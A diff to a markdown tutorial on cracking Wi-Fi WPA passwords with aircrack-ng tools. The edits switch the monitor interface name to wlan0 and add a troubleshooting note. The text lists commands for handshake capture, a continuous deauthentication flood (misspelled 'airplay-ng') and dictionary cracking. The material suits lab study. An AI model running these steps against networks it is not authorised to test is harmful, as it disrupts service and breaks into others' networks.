@@ -29,13 +29,15 @@ Next, we will activate the monitor mode on your interface:
 
 `sudo airmon-ng start <interface_name>`
 
-You should see a new interface with `sudo airmon-ng` named `mon0` or equivalent.
+We will receive a response that our interface is set as monitor mode. Let's call it wlan0.
+
+> **Note 4**: If you have an error, you might to run the following command `sudo airmon-ng check kill` and retry `sudo airmon-ng start <interface_name>`.
 
 # Step 2 - List the network around you
 
 We will launch the command:
 
-`sudo airodump-ng mon0`
+`sudo airodump-ng wlan0`
 
 Then, you should see an output like the one below.
 
@@ -57,15 +59,15 @@ We will start by running the command `airodump-ng` with four arguments:
 * `-w <file_name>` is to create a new file wich will contain the data collected ;
 * `-c <channel_number>` is to select the channel we are going to listen ;
 * `-bssid <mac_address>` is to select the network ;
-* `mon0` is to specify the interface we are going to use.
+* `wlan0` is to specify the interface we are going to use.
 
 The complete command is:
 
-`airodump-ng -w output -c 3 -bssid AB:CD:EF:01:23:F9 mon0`
+`airodump-ng -w output -c 3 -bssid AB:CD:EF:01:23:F9 wlan0`
 
 If you are impatient to wait for a host to connect or reconnect, you can use this command in a new window to make the process faster:
 
-`airplay-ng -0 0 -a AB:CD:EF:01:23:F9 mon0`
+`airplay-ng -0 0 -a AB:CD:EF:01:23:F9 wlan0`
 
 After two minutes, you should have collected enough data to stop both commands.
 
@@ -73,7 +75,7 @@ After two minutes, you should have collected enough data to stop both commands.
 
 We will now crack the password with a dictionary list. 
 
-> **Note 4**: If you don't have it on your VM, here is a link that can help you: [SecLists](https://github.com/danielmiessler/SecLists/tree/master/Passwords)
+> **Note 5**: If you don't have it on your VM, here is a link that can help you: [SecLists](https://github.com/danielmiessler/SecLists/tree/master/Passwords)
 
 We are going to use the following command:
 
